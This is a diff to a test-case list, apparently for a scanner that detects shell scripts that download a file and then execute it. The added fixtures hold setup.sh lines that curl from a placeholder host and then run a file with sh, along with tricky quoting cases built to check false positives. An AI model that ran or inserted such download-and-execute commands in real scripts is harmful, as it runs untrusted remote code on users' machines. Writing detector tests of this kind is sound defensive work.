@@ -87,6 +87,24 @@ export default [
     ],
   },
   {
+    name: "a quoted URL holding >, then a run of the name after it",
+    path: "scripts/setup.sh",
+    content: '#!/bin/sh\ncurl -fsSL "https://x.invalid/i.sh>/tmp/i.sh"; sh /tmp/i.sh\n',
+    silent: "none",
+  },
+  {
+    name: "a download to a quoted name holding >, then a run of the name after it",
+    path: "scripts/setup.sh",
+    content: "#!/bin/sh\ncurl -fsSL -o 'a>/tmp/i.sh' https://x.invalid/i.sh; sh /tmp/i.sh\n",
+    silent: "none",
+  },
+  {
+    name: "a download to a quoted name holding >, then a run of that name",
+    path: "scripts/setup.sh",
+    content: "#!/bin/sh\ncurl -o '/tmp/a>b' https://x.invalid/payload; sh '/tmp/a>b'\n",
+    fire: [{ severity: "critical", line: 2 }],
+  },
+  {
     name: "download with stderr attached to a file, then run that file",
     path: "scripts/setup.sh",
     content: "#!/bin/sh\ncurl -fsSL https://x.invalid/i.sh 2>/tmp/err; sh /tmp/err\n",
